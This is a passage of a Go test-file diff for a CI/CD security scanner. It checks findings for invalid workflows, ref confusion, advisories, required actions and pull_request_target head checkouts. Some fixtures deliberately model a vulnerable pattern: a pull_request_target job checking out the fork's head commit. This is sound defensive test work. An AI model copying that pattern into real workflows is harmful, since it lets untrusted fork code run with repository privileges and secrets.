 		t.Fatalf("expected id 9, linked 9: expected 0 ISSUE-601, got %d", got)
+	}
+
+	// Expectation set and nothing linked at all: _mismatch_msg's other form,
+	// which no fixture reached before this round. It must name what was
+	// expected without inventing a linked project to compare it against.
+	if got := oneMessage601(gl(&ir.SecurityPolicyProjectState{Known: true, LinkedProjectID: 0}), expect9); got != "No GitLab security policy project is linked (expected id `9`)." {
+		t.Errorf("an unlinked project under an id expectation must name the expectation alone: %q", got)
 	}
 
 	// Path mode: expectedProjectPath, compared case-insensitively.
@@ -3973,8 +5617,9 @@ func TestIssue601_SecurityPolicyProject(t *testing.T) {
 	if got := count601(gl(&ir.SecurityPolicyProjectState{Known: true, LinkedProjectID: 5, LinkedProjectPath: "grp/policies"}), expectPath); got != 0 {
 		t.Fatalf("path mode, case-insensitive match: expected 0 ISSUE-601, got %d", got)
 	}
-	if got := count601(gl(&ir.SecurityPolicyProjectState{Known: true, LinkedProjectID: 5, LinkedProjectPath: "grp/other"}), expectPath); got != 1 {
-		t.Fatalf("path mode, mismatch: expected 1 ISSUE-601, got %d", got)
+	// The path-present branch: both the id and the path are named, each quoted.
+	if got := oneMessage601(gl(&ir.SecurityPolicyProjectState{Known: true, LinkedProjectID: 5, LinkedProjectPath: "grp/other"}), expectPath); !strings.Contains(got, "(id `5`, path `grp/other`)") {
+		t.Errorf("a linkage with a path must name both, each backquoted: %q", got)
 	}
 
 	// Precedence: when both id and path are set, the id is authoritative — a
@@ -3992,6 +5637,104 @@ func TestIssue601_SecurityPolicyProject(t *testing.T) {
 	if got := count601(gl(nil), expect9); got != 0 {
 		t.Fatalf("no security-policy projection must abstain, got %d ISSUE-601", got)
 	}
+}
+
+// TestIssue423_InvalidWorkflow flags a GitHub workflow file this scan
+// fetched but could not parse. One finding per entry of
+// pipeline.InvalidWorkflows, keyed on the file (#517).
+func TestIssue423_InvalidWorkflow(t *testing.T) {
+	engine := opaengine.New()
+	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
+		t.Fatalf("load embedded policies: %v", err)
+	}
+	only423 := func(p *ir.NormalizedPipeline) []opaengine.Finding {
+		t.Helper()
+		findings, err := evaluateStrict(engine, context.Background(), p, nil)
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
+		}
+		var out []opaengine.Finding
+		for _, f := range findings {
+			if f.Code == "ISSUE-423" {
+				out = append(out, f)
+			}
+		}
+		return out
+	}
+
+	t.Run("two invalid workflows, two findings", func(t *testing.T) {
+		p := &ir.NormalizedPipeline{
+			Provider: ir.ProviderGitHub,
+			InvalidWorkflows: []ir.InvalidWorkflow{
+				{Path: ".github/workflows/anchor-aliases.yml", Error: "yaml: unknown anchor 'checkout_with' referenced"},
+				{Path: ".github/workflows/duplicate-key.yml", Error: "yaml: line 4: mapping key \"on\" already defined"},
+			},
+		}
+		findings := only423(p)
+		if len(findings) != 2 {
+			t.Fatalf("expected 2 findings, got %d: %+v", len(findings), findings)
+		}
+		byFile := map[string]opaengine.Finding{}
+		for _, f := range findings {
+			byFile[f.File] = f
+		}
+		f, ok := byFile[".github/workflows/anchor-aliases.yml"]
+		if !ok {
+			t.Fatalf("expected a finding for anchor-aliases.yml, got %+v", findings)
+		}
+		wantMessage := `workflow file ".github/workflows/anchor-aliases.yml" could not be parsed as a workflow: yaml: unknown anchor 'checkout_with' referenced`
+		if f.Message != wantMessage {
+			t.Errorf("message = %q, want %q", f.Message, wantMessage)
+		}
+		if f.Severity != "low" {
+			t.Errorf("severity = %q, want %q", f.Severity, "low")
+		}
+	})
+
+	// Two invalid files must identify as two distinct issues, not one: the
+	// {file} declaration (finding/identity/declarations.go) keys ISSUE-423
+	// on the file, so their fingerprints must differ even though every
+	// other field (code, severity) is the same.
+	t.Run("two invalid workflows, distinct fingerprints", func(t *testing.T) {
+		p := &ir.NormalizedPipeline{
+			Provider: ir.ProviderGitHub,
+			InvalidWorkflows: []ir.InvalidWorkflow{
+				{Path: ".github/workflows/anchor-aliases.yml", Error: "yaml: unknown anchor 'checkout_with' referenced"},
+				{Path: ".github/workflows/duplicate-key.yml", Error: "yaml: line 4: mapping key \"on\" already defined"},
+			},
+		}
+		findings := only423(p)
+		if len(findings) != 2 {
+			t.Fatalf("expected 2 findings, got %d: %+v", len(findings), findings)
+		}
+		fp0, ok0 := findings[0].Identity()
+		fp1, ok1 := findings[1].Identity()
+		if !ok0 || !ok1 {
+			t.Fatalf("expected both findings to carry an identity, got ok0=%v ok1=%v", ok0, ok1)
+		}
+		if identity.Fingerprint(findings[0].IdentityInput()) == identity.Fingerprint(findings[1].IdentityInput()) {
+			t.Fatalf("expected distinct fingerprints for two different files, got the same for both: %+v / %+v", fp0, fp1)
+		}
+	})
+
+	t.Run("no invalid workflows, no findings", func(t *testing.T) {
+		p := &ir.NormalizedPipeline{Provider: ir.ProviderGitHub}
+		if got := len(only423(p)); got != 0 {
+			t.Fatalf("expected no findings, got %d", got)
+		}
+	})
+
+	t.Run("gitlab provider never fires", func(t *testing.T) {
+		p := &ir.NormalizedPipeline{
+			Provider: ir.ProviderGitLab,
+			InvalidWorkflows: []ir.InvalidWorkflow{
+				{Path: ".github/workflows/anchor-aliases.yml", Error: "yaml: unknown anchor 'checkout_with' referenced"},
+			},
+		}
+		if got := len(only423(p)); got != 0 {
+			t.Fatalf("expected no findings on gitlab, got %d", got)
+		}
+	})
 }
 
 // TestIssue422_AnonymousDefinition flags workflow files without a
@@ -4029,7 +5772,7 @@ func TestIssue422_AnonymousDefinition(t *testing.T) {
 			if err != nil {
 				t.Fatalf("scan: %v", err)
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -4081,7 +5824,7 @@ func TestIssue422_MissingConcurrency(t *testing.T) {
 			if err != nil {
 				t.Fatalf("scan: %v", err)
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -4169,7 +5912,7 @@ func runGitHubFixtureCasesWithConfig(t *testing.T, code string, cases []struct {
 			if err != nil {
 				t.Fatalf("scan: %v", err)
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -4269,7 +6012,7 @@ func TestIssue606_DependabotInsecureExec(t *testing.T) {
 			if err != nil {
 				t.Fatalf("scan: %v", err)
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -4352,7 +6095,7 @@ func TestIssue607_DependabotMissingCooldown(t *testing.T) {
 			if err != nil {
 				t.Fatalf("scan: %v", err)
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -4391,11 +6134,76 @@ func TestIssue415_PullRequestTargetWithHeadCheckout(t *testing.T) {
 	}{
 		{"violation_head_sha.yml", []string{"violation_head_sha/preview"}},
 		{"violation_head_ref.yml", []string{"violation_head_ref/preview"}},
+		{"violation_job_output.yml", []string{"violation_job_output/preview"}},
+		{"violation_job_output_env.yml", []string{"violation_job_output_env/preview"}},
+		{"clean_job_output_base_sha.yml", nil},
+		{"downgraded_job_output_source_guard.yml", []string{"downgraded_job_output_source_guard/preview"}},
 		{"clean_no_ref.yml", nil},
 		{"clean_pull_request.yml", nil},
-		{"clean_fork_guard.yml", nil},
+		{"downgraded_fork_guard.yml", []string{"downgraded_fork_guard/preview"}},
 	}
 	runGitHubFixtureCases(t, "ISSUE-804", cases)
+}
+
+// TestIssue804_ForkGuardDowngradesNeverSuppresses pins that a job whose
+// `if:` restricts it to same-repository pull requests still carries its
+// head-checkout finding, marked forkGuard: the guard is read off the
+// condition's text, a downgrade (control.markGatedFindings prices it Low
+// with the gate note), never a proof strong enough to drop the finding.
+func TestIssue804_ForkGuardDowngradesNeverSuppresses(t *testing.T) {
+	engine := opaengine.New()
+	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
+		t.Fatalf("load embedded policies: %v", err)
+	}
+	const guard = "github.event.pull_request.head.repo.full_name == github.repository"
+	checkout := ir.Action{Uses: "actions/checkout@v4", With: map[string]any{"ref": "${{ github.event.pull_request.head.sha }}"}}
+	guardedCheckout := checkout
+	guardedCheckout.If = guard
+	headSource := func(conditions ...string) ir.RefSource {
+		return ir.RefSource{Ref: "github.event.pull_request.head.sha", Conditions: conditions}
+	}
+	viaOutput := func(sources ...ir.RefSource) ir.Job {
+		return ir.Job{Name: "preview", Triggers: []string{"pull_request_target"}, Uses: []ir.Action{{
+			Uses: "actions/checkout@v4", With: map[string]any{"ref": "${{ needs.ctx.outputs.sha }}"}, RefSources: sources,
+		}}}
+	}
+	cases := []struct {
+		name    string
+		job     ir.Job
+		guarded bool
+	}{
+		// The job-level if: gates every step, the checkout included.
+		{"job level if", ir.Job{Name: "preview", Triggers: []string{"pull_request_target"}, If: guard, Conditions: []string{guard}, Uses: []ir.Action{checkout}}, true},
+		// The checkout step's own if: gates the checkout.
+		{"checkout step if", ir.Job{Name: "preview", Triggers: []string{"pull_request_target"}, Conditions: []string{guard}, Uses: []ir.Action{guardedCheckout}}, true},
+		// A guard on another step (a deploy after the build) gates nothing
+		// the checkout runs: the fork code already executed unguarded.
+		{"unrelated step if", ir.Job{Name: "preview", Triggers: []string{"pull_request_target"}, Conditions: []string{guard}, Uses: []ir.Action{checkout}}, false},
+		{"no guard", ir.Job{Name: "preview", Triggers: []string{"pull_request_target"}, Uses: []ir.Action{checkout}}, false},
+		// A ref read from an output (#747): the guard counts where the
+		// output is set, when every PR head the ref can hold is under one.
+		{"guarded source", viaOutput(headSource(guard)), true},
+		{"one source of two guarded", viaOutput(headSource(guard), headSource()), false},
+		{"unguarded source", viaOutput(headSource()), false},
+	}
+	for _, c := range cases {
+		findings, err := evaluateStrict(engine, context.Background(), &ir.NormalizedPipeline{Provider: ir.ProviderGitHub, Jobs: []ir.Job{c.job}}, nil)
+		if err != nil {
+			t.Fatalf("%s: evaluate: %v", c.name, err)
+		}
+		var hit *opaengine.Finding
+		for i := range findings {
+			if findings[i].Code == "ISSUE-804" {
+				hit = &findings[i]
+			}
+		}
+		if hit == nil {
+			t.Fatalf("%s: no ISSUE-804 finding", c.name)
+		}
+		if got, _ := hit.Data["forkGuard"].(bool); got != c.guarded {
+			t.Errorf("%s: forkGuard = %v, want %v (Data=%+v)", c.name, hit.Data["forkGuard"], c.guarded, hit.Data)
+		}
+	}
 }
 
 // TestIssue215_TemplateInjectionVars flags scripts that expand
@@ -4449,21 +6257,39 @@ func TestIssue402_RefConfusion(t *testing.T) {
 	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
 		t.Fatalf("load embedded policies: %v", err)
 	}
+	ambiguous := &ir.ActionMetadata{RefKind: "tag", RefExists: true, RefIsAmbiguous: true, RefBranchDiffers: true}
 
 	cases := []struct {
-		name     string
-		action   ir.Action
-		wantHits int
+		name       string
+		action     ir.Action
+		wantHits   int
+		wantLocked bool
 	}{
 		{
 			name:     "ambiguous tag+branch flagged",
-			action:   ir.Action{Uses: "owner/repo@v1", Metadata: &ir.ActionMetadata{RefKind: "tag", RefExists: true, RefIsAmbiguous: true}},
+			action:   ir.Action{Uses: "owner/repo@v1", Metadata: ambiguous},
 			wantHits: 1,
 		},
 		{
 			name:     "unambiguous tag silent",
 			action:   ir.Action{Uses: "actions/checkout@v4", Metadata: &ir.ActionMetadata{RefKind: "tag", RefExists: true}},
 			wantHits: 0,
+		},
+		{
+			name:       "locked by the workflow lockfile",
+			action:     ir.Action{Uses: "owner/repo@v1", LockedByLockfile: true, Metadata: ambiguous},
+			wantHits:   1,
+			wantLocked: true,
+		},
+		{
+			name:     "locked, tag and branch on the same commit keeps its finding",
+			action:   ir.Action{Uses: "owner/repo@v1", LockedByLockfile: true, Metadata: &ir.ActionMetadata{RefKind: "tag", RefExists: true, RefIsAmbiguous: true}},
+			wantHits: 1,
+		},
+		{
+			name:     "locked but pulled in by a composite action keeps its finding",
+			action:   ir.Action{Uses: "owner/repo@v1", LockedByLockfile: true, Via: []string{"o/composite@v2"}, Metadata: ambiguous},
+			wantHits: 1,
 		},
 		{
 			name:     "missing metadata abstains",
@@ -4478,14 +6304,19 @@ func TestIssue402_RefConfusion(t *testing.T) {
 				Provider: ir.ProviderGitHub,
 				Jobs:     []ir.Job{{Name: "build", Uses: []ir.Action{tc.action}}},
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
 			hits := 0
 			for _, f := range findings {
-				if f.Code == "ISSUE-402" {
-					hits++
+				if f.Code != "ISSUE-402" {
+					continue
+				}
+				hits++
+				locked := f.Data["occurrenceSeverity"] == "low" && strings.Contains(f.Message, "the job does not start")
+				if locked != tc.wantLocked {
+					t.Errorf("locked = %v, want %v: %v, %q", locked, tc.wantLocked, f.Data, f.Message)
 				}
 			}
 			if hits != tc.wantHits {
@@ -4568,7 +6399,7 @@ func TestIssue707_ImpostorCommit(t *testing.T) {
 				Provider: ir.ProviderGitHub,
 				Jobs:     []ir.Job{{Name: "build", Uses: []ir.Action{tc.action}}},
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -4665,7 +6496,7 @@ func TestIssue709_StaleActionRef(t *testing.T) {
 				Provider: ir.ProviderGitHub,
 				Jobs:     []ir.Job{{Name: "build", Uses: []ir.Action{tc.action}}},
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -4767,7 +6598,7 @@ func TestIssue708_RefVersionMismatch(t *testing.T) {
 				Provider: ir.ProviderGitHub,
 				Jobs:     []ir.Job{{Name: "build", Uses: []ir.Action{tc.action}}},
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -4823,7 +6654,7 @@ func TestIssue402_GitLabRefConfusion(t *testing.T) {
 				Provider: ir.ProviderGitLab,
 				Includes: []ir.Include{tc.include},
 			}
-			findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -4862,7 +6693,7 @@ func TestIssue114_KnownVulnerableAction(t *testing.T) {
 				},
 			}},
 		}
-		findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
@@ -4885,6 +6716,71 @@ func TestIssue114_KnownVulnerableAction(t *testing.T) {
 		}
 	})
 
+	// The severity of each advisory rides on the finding, for the path
+	// assembly's advisory cap.
+	t.Run("carries the advisory severities", func(t *testing.T) {
+		pipeline := &ir.NormalizedPipeline{
+			Provider: ir.ProviderGitHub,
+			Jobs: []ir.Job{{
+				Name: "publish",
+				Uses: []ir.Action{{Uses: "pypa/gh-action-pypi-publish@v1.12.4", Line: 10, Metadata: &ir.ActionMetadata{
+					RefKind: "tag", RefExists: true, Advisories: []string{"GHSA-low1-aaaa-bbbb"},
+					AdvisorySeverities: map[string]string{"GHSA-low1-aaaa-bbbb": "low"},
+				}}},
+			}},
+		}
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
+		}
+		hits := 0
+		for _, f := range findings {
+			if f.Code != "ISSUE-703" {
+				continue
+			}
+			hits++
+			sevs, _ := f.Data["advisorySeverities"].(map[string]any)
+			if sevs["GHSA-low1-aaaa-bbbb"] != "low" {
+				t.Errorf("advisorySeverities = %v", f.Data["advisorySeverities"])
+			}
+		}
+		if hits != 1 {
+			t.Fatalf("expected 1 ISSUE-703 finding, got %d", hits)
+		}
+	})
+
+	// Two advisories on one ref: each id keeps its own severity.
+	t.Run("carries the severity of every advisory", func(t *testing.T) {
+		pipeline := &ir.NormalizedPipeline{
+			Provider: ir.ProviderGitHub,
+			Jobs: []ir.Job{{
+				Name: "publish",
+				Uses: []ir.Action{{Uses: "pypa/gh-action-pypi-publish@v1.12.4", Line: 10, Metadata: &ir.ActionMetadata{
+					RefKind: "tag", RefExists: true, Advisories: []string{"GHSA-low1-aaaa-bbbb", "GHSA-med1-cccc-dddd"},
+					AdvisorySeverities: map[string]string{"GHSA-low1-aaaa-bbbb": "low", "GHSA-med1-cccc-dddd": "medium"},
+				}}},
+			}},
+		}
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
+		}
+		hits := 0
+		for _, f := range findings {
+			if f.Code != "ISSUE-703" {
+				continue
+			}
+			hits++
+			sevs, _ := f.Data["advisorySeverities"].(map[string]any)
+			if len(sevs) != 2 || sevs["GHSA-low1-aaaa-bbbb"] != "low" || sevs["GHSA-med1-cccc-dddd"] != "medium" {
+				t.Errorf("advisorySeverities = %v, want both ids rated", f.Data["advisorySeverities"])
+			}
+		}
+		if hits != 1 {
+			t.Fatalf("expected 1 ISSUE-703 finding, got %d", hits)
+		}
+	})
+
 	t.Run("multi-advisory lists every GHSA URL", func(t *testing.T) {
 		pipeline := &ir.NormalizedPipeline{
 			Provider: ir.ProviderGitHub,
@@ -4895,7 +6791,7 @@ func TestIssue114_KnownVulnerableAction(t *testing.T) {
 				},
 			}},
 		}
-		findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
@@ -4929,7 +6825,7 @@ func TestIssue114_KnownVulnerableAction(t *testing.T) {
 				},
 			}},
 		}
-		findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
@@ -4953,7 +6849,7 @@ func TestIssue714_MutableRemoteExec(t *testing.T) {
 	}
 
 	codeHits := func(pipeline *ir.NormalizedPipeline, code string) (int, string) {
-		findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
@@ -5055,7 +6951,7 @@ func TestIssue108_ActionArchivedRepo(t *testing.T) {
 				},
 			}},
 		}
-		findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
@@ -5087,7 +6983,7 @@ func TestIssue108_ActionArchivedRepo(t *testing.T) {
 				},
 			}},
 		}
-		findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
@@ -5108,7 +7004,7 @@ func TestIssue108_ActionArchivedRepo(t *testing.T) {
 				},
 			}},
 		}
-		findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
@@ -5137,7 +7033,7 @@ func TestIssue713_ActionAuthorizedSources(t *testing.T) {
 		t.Helper()
 		job := ir.Job{Name: "build", Uses: actions, ReusableWorkflowUses: reusable}
 		pipeline := &ir.NormalizedPipeline{Provider: ir.ProviderGitHub, Jobs: []ir.Job{job}}
-		findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
@@ -5271,7 +7167,7 @@ func TestIssue713_ActionAuthorizedSources(t *testing.T) {
 			ProjectPath: projectPath,
 			Jobs:        []ir.Job{{Name: "build", Uses: actions}},
 		}
-		findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
@@ -5402,7 +7298,7 @@ func TestProviderGuards_SuppressGitHubOnlyRulesOnGitLab(t *testing.T) {
 	countCode := func(t *testing.T, provider ir.Provider, job ir.Job, code string) int {
 		t.Helper()
 		pipeline := &ir.NormalizedPipeline{Provider: provider, Jobs: []ir.Job{job}}
-		findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
@@ -5474,7 +7370,7 @@ func TestIssue609_SASTWorkflowMissing(t *testing.T) {
 				Uses:       []ir.Action{{Uses: "actions/checkout@v4"}},
 			}},
 		}
-		findings, _ := engine.Evaluate(context.Background(), pipeline, nil)
+		findings, _ := evaluateStrict(engine, context.Background(), pipeline, nil)
 		hits := 0
 		for _, f := range findings {
 			if f.Code == "ISSUE-904" {
@@ -5494,7 +7390,7 @@ func TestIssue609_SASTWorkflowMissing(t *testing.T) {
 				Uses:       []ir.Action{{Uses: "github/codeql-action/analyze@v3"}},
 			}},
 		}
-		findings, _ := engine.Evaluate(context.Background(), pipeline, nil)
+		findings, _ := evaluateStrict(engine, context.Background(), pipeline, nil)
 		for _, f := range findings {
 			if f.Code == "ISSUE-904" {
 				t.Fatalf("unexpected ISSUE-904 on SAST-equipped repo: %+v", f)
@@ -5513,7 +7409,7 @@ func TestIssue608_DependencyUpdateToolMissing(t *testing.T) {
 	baseJobs := []ir.Job{{Name: "build", OriginFile: "/tmp/.github/workflows/build.yml"}}
 	t.Run("no-tool", func(t *testing.T) {
 		pipeline := &ir.NormalizedPipeline{Provider: ir.ProviderGitHub, Jobs: baseJobs}
-		findings, _ := engine.Evaluate(context.Background(), pipeline, nil)
+		findings, _ := evaluateStrict(engine, context.Background(), pipeline, nil)
 		hits := 0
 		for _, f := range findings {
 			if f.Code == "ISSUE-903" {
@@ -5530,7 +7426,7 @@ func TestIssue608_DependencyUpdateToolMissing(t *testing.T) {
 			Jobs:       baseJobs,
 			Dependabot: &ir.DependabotConfig{Path: "/tmp/.github/dependabot.yml"},
 		}
-		findings, _ := engine.Evaluate(context.Background(), pipeline, nil)
+		findings, _ := evaluateStrict(engine, context.Background(), pipeline, nil)
 		for _, f := range findings {
 			if f.Code == "ISSUE-903" {
 				t.Fatalf("unexpected ISSUE-903 on dependabot-equipped repo: %+v", f)
@@ -5543,7 +7439,7 @@ func TestIssue608_DependencyUpdateToolMissing(t *testing.T) {
 			Jobs:               baseJobs,
 			RenovateConfigPath: "/tmp/renovate.json",
 		}
-		findings, _ := engine.Evaluate(context.Background(), pipeline, nil)
+		findings, _ := evaluateStrict(engine, context.Background(), pipeline, nil)
 		for _, f := range findings {
 			if f.Code == "ISSUE-903" {
 				t.Fatalf("unexpected ISSUE-903 on renovate-equipped repo: %+v", f)
@@ -5562,7 +7458,7 @@ func TestIssue610_SecurityPolicyMissing(t *testing.T) {
 	baseJobs := []ir.Job{{Name: "build", OriginFile: "/tmp/.github/workflows/build.yml"}}
 	t.Run("missing", func(t *testing.T) {
 		pipeline := &ir.NormalizedPipeline{Provider: ir.ProviderGitHub, Jobs: baseJobs}
-		findings, _ := engine.Evaluate(context.Background(), pipeline, nil)
+		findings, _ := evaluateStrict(engine, context.Background(), pipeline, nil)
 		hits := 0
 		for _, f := range findings {
 			if f.Code == "ISSUE-905" {
@@ -5579,7 +7475,7 @@ func TestIssue610_SecurityPolicyMissing(t *testing.T) {
 			Jobs:               baseJobs,
 			SecurityPolicyPath: "/tmp/SECURITY.md",
 		}
-		findings, _ := engine.Evaluate(context.Background(), pipeline, nil)
+		findings, _ := evaluateStrict(engine, context.Background(), pipeline, nil)
 		for _, f := range findings {
 			if f.Code == "ISSUE-905" {
 				t.Fatalf("unexpected ISSUE-905: %+v", f)
@@ -5609,7 +7505,7 @@ func TestIssue107_DockerfileUnpinnedBase(t *testing.T) {
 			},
 		},
 	}
-	findings, _ := engine.Evaluate(context.Background(), pipeline, nil)
+	findings, _ := evaluateStrict(engine, context.Background(), pipeline, nil)
 	hits := 0
 	for _, f := range findings {
 		if f.Code == "ISSUE-706" {
@@ -5622,11 +7518,14 @@ func TestIssue107_DockerfileUnpinnedBase(t *testing.T) {
 }
 
 // TestIssue416_RequiredActionMissing covers the GitHub counterpart
-// of ISSUE-408: one finding per missing required action / reusable
-// workflow per DNF group. Verifies (a) step-level uses, (b) job-
-// level reusable workflow uses, (c) ref-agnostic match,
-// (d) slash-guard against accidental prefix collisions, and
-// (e) the outer-OR satisfaction short-circuit.
+// of ISSUE-408 and pins row 107 (platform QUESTIONS, 2026-09-18):
+// when no requiredGroups alternative is satisfied the rule emits ONE
+// finding for the whole policy, carrying every missing action or
+// reusable workflow as data (one list per alternative, in config
+// order). Verifies (a) step-level uses, (b) job-level reusable
+// workflow uses, (c) ref-agnostic match, (d) slash-guard against
+// accidental prefix collisions, and (e) the outer-OR satisfaction
+// short-circuit.
 func TestIssue416_RequiredActionMissing(t *testing.T) {
 	engine := opaengine.New()
 	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
@@ -5642,7 +7541,9 @@ func TestIssue416_RequiredActionMissing(t *testing.T) {
 		},
 	}
 
-	t.Run("missing entries from every group surface as findings", func(t *testing.T) {
+	const allMissing = `no required action or reusable workflow group is satisfied: group 0 missing "myorg/sast-scan", "myorg/policy/.github/workflows/policy.yml"; group 1 missing "myorg/full-security"`
+
+	t.Run("no group satisfied names every missing entry once", func(t *testing.T) {
 		pipeline := &ir.NormalizedPipeline{
 			Provider: ir.ProviderGitHub,
 			Jobs: []ir.Job{
@@ -5652,28 +7553,39 @@ func TestIssue416_RequiredActionMissing(t *testing.T) {
 				},
 			},
 		}
-		findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
-		hits := map[string]bool{}
-		for _, f := range findings {
-			if f.Code == "ISSUE-417" {
-				requiredAction, _ := f.Data["requiredAction"].(string)
-				hits[requiredAction] = true
-			}
+		assertOneMissingGroupsFinding(t, findings, "ISSUE-417", allMissing,
+			[][]string{
+				{"myorg/sast-scan", "myorg/policy/.github/workflows/policy.yml"},
+				{"myorg/full-security"},
+			},
+			"requiredAction", "required", "groupIndex")
+	})
+
+	t.Run("a half-satisfied group reports only what it still misses", func(t *testing.T) {
+		pipeline := &ir.NormalizedPipeline{
+			Provider: ir.ProviderGitHub,
+			Jobs: []ir.Job{
+				{
+					Name: "ci/security",
+					Uses: []ir.Action{{Uses: "myorg/sast-scan@v2"}},
+				},
+			},
 		}
-		for _, want := range []string{"myorg/sast-scan", "myorg/policy/.github/workflows/policy.yml", "myorg/full-security"} {
-			if !hits[want] {
-				t.Errorf("expected ISSUE-417 finding for %q; got hits=%v", want, hits)
-			}
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
 		}
-		assertSubjectKey(t, findings, "ISSUE-417", "requiredAction", []string{
-			"myorg/sast-scan",
-			"myorg/policy/.github/workflows/policy.yml",
-			"myorg/full-security",
-		})
-		assertNoJob(t, findings, "ISSUE-417")
+		assertOneMissingGroupsFinding(t, findings, "ISSUE-417",
+			`no required action or reusable workflow group is satisfied: group 0 missing "myorg/policy/.github/workflows/policy.yml"; group 1 missing "myorg/full-security"`,
+			[][]string{
+				{"myorg/policy/.github/workflows/policy.yml"},
+				{"myorg/full-security"},
+			},
+			"requiredAction", "required", "groupIndex")
 	})
 
 	t.Run("step-level uses with pinned SHA satisfies ref-agnostic match", func(t *testing.T) {
@@ -5692,7 +7604,7 @@ func TestIssue416_RequiredActionMissing(t *testing.T) {
 				},
 			},
 		}
-		findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
@@ -5719,7 +7631,7 @@ func TestIssue416_RequiredActionMissing(t *testing.T) {
 				},
 			},
 		}
-		findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
@@ -5742,19 +7654,18 @@ func TestIssue416_RequiredActionMissing(t *testing.T) {
 				},
 			},
 		}
-		findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
-		matched := false
-		for _, f := range findings {
-			if f.Code == "ISSUE-417" && f.Data["requiredAction"] == "myorg/sast-scan" {
-				matched = true
-			}
-		}
-		if !matched {
